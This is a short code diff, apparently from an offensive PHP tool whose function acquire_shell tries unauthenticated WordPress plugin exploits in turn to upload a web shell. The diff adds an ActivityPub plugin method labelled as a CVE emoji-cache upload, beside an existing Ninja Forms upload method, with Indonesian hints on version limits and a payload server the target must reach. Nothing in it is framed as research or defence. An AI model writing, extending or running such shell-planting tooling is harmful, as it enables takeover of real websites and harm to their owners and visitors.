@@ -66,6 +66,12 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
              return try_ninjaforms($h, $shellName, $v !== null && version_compare($v, '3.3.26', '>'), $v);
          },
          'hint' => 'butuh Ninja Forms + File Uploads aktif (versi <= 3.3.26)'],
+        ['slug' => 'activitypub', 'type' => 'activitypub (CVE-2026-131965 emoji cache upload)',
+         'fn' => function () use ($h, $opts, $recon, $uploadsUrl) {
+             $v = $recon['plugins']['activitypub']['version'] ?? null;
+             return try_activitypub($h, $opts, $uploadsUrl, $v !== null && version_compare($v, '9.4.3', '>'), $v);
+         },
+         'hint' => 'butuh plugin aktif + post komentar open + payload server ke-reach target (versi <= 9.4.3; atau --ap-url)'],
     ];
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
